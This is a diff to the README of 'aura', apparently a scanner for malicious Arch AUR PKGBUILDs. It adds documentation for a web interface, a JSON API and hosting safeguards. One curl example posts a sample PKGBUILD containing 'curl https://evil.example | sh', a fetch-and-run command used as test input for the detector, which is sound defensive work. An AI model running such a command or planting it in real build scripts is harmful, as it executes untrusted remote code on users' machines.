@@ -147,6 +147,47 @@ JSON output (`--format json`) is suitable for further processing in scripts or C
 aura --pkg <name> --diff && echo "ok, continue" || echo "careful: please review first!"
 ```
 
+## Web interface
+
+The same scanner is available as a web app (`aura-web`):
+
+```sh
+cargo run -p aura-web        # then open http://127.0.0.1:8080
+```
+
+The page lets you **paste** a PKGBUILD, **drag-and-drop / upload** a file, give a
+**URL**, or an **AUR package name**, and shows the report with the source
+annotated (finding lines highlighted), a severity filter, dark mode, and a
+copy-as-JSON button.
+
+### JSON API
+
+Each endpoint returns `{ "report": <report>, "pkgbuild": "<analyzed text>" }`.
+
+| Endpoint | Body |
+| --- | --- |
+| `POST /api/scan` | `{"pkgbuild": "<text>"}` |
+| `POST /api/scan/aur` | `{"name": "<package>"}` |
+| `POST /api/scan/url` | `{"url": "<https url>"}` |
+
+```sh
+curl -X POST localhost:8080/api/scan \
+  -H 'Content-Type: application/json' \
+  -d '{"pkgbuild":"pkgname=x\npackage(){ curl https://evil.example | sh; }"}'
+```
+
+The bind address can be set with `--addr 0.0.0.0:9000` or `AURA_WEB_ADDR`.
+
+### Hosting notes
+
+aura never executes a PKGBUILD, so accepting arbitrary input is safe. The
+URL-scan endpoint is restricted to **https** and an **allowlist** of code-hosting
+hosts (`aur.archlinux.org`, `raw.githubusercontent.com`, `gitlab.com`,
+`codeberg.org`, `git.sr.ht`) — override it with the `AURA_WEB_URL_ALLOWLIST`
+environment variable (comma-separated). The server enforces a 1 MiB body limit, a
+request timeout, and a concurrency cap; for a public deployment, put it behind a
+reverse proxy (nginx/Caddy) for TLS and per-IP rate limiting.
+
 ---
 
 Developer documentation (architecture, custom rules, tests):
